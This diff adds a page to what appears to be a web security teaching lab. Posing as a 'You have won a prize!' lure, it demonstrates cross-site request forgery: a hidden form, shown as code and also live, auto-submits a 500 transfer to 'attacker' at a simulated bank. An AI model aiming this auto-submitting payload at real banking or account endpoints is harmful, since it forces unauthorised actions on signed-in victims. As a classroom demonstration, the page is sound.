@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>You have won a prize!</title>
+<link rel="stylesheet" href="assets/style.css">
+<script src="assets/lab.js"></script>
+</head>
+<body>
+<div class="app">
+  <script>labUrlBar('free-prizes.example/claim');</script>
+
+  <div class="page warnpage">
+    <h1 style="color:var(--gold)">Congratulations!</h1>
+    <p class="sub-t">You are today's lucky visitor. Your gift is being prepared&hellip;</p>
+
+    <p style="font-size:.95rem">This page is not related to your bank. It just contains a hidden form that
+       posts to the bank. Because the browser attaches the bank's cookie automatically, the transfer goes
+       through if you are signed in &mdash; no click needed.</p>
+
+    <pre>&lt;form action="bank.html" method="GET"&gt;   &lt;!-- simulates a POST to lab-bank.local --&gt;
+  &lt;input type="hidden" name="to" value="attacker"&gt;
+  &lt;input type="hidden" name="amount" value="500"&gt;
+  &lt;input type="hidden" name="_method" value="POST"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit()&lt;/script&gt;</pre>
+
+    <p id="status" style="color:var(--teal);font-size:.9rem">Submitting the hidden form&hellip;</p>
+
+    <div class="btns">
+      <button class="btn go" type="button" id="go">Re-send the forged transfer</button>
+    </div>
+
+    <p class="note">An auto-submitting POST form is the classic CSRF payload: it needs no interaction and no
+       token, only your live session.</p>
+    <a class="back" href="index.html">&larr; Back to the lab</a>
+  </div>
+</div>
+
+<!-- The forged cross-site form. In a real attack this would target the bank's POST endpoint;
+     here it opens bank.html with _method=POST so the simulated bank treats it as a POST. -->
+<form id="csrf" action="bank.html" method="GET" target="_blank">
+  <input type="hidden" name="to" value="attacker">
+  <input type="hidden" name="amount" value="500">
+  <input type="hidden" name="_method" value="POST">
+</form>
+<script>
+(function () {
+  function fire() { document.getElementById('csrf').submit(); }
+  document.getElementById('go').addEventListener('click', fire);
+  /* Auto-submit shortly after load, the way a real CSRF page would. */
+  setTimeout(fire, 600);
+})();
+</script>
+</body>
+</html>
